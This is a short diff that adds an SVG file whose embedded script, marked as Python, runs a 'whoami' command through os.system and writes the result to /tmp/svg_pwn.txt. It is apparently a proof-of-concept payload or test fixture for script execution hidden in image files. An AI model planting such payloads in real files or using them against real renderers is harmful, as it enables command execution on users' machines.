@@ -1,0 +1,7 @@
+<?xml version="1.0"?>
+<svg xmlns="http://www.w3.org/2000/svg">
+  <script type="text/python">
+import os
+os.system("whoami > /tmp/svg_pwn.txt")
+  </script>
+</svg>
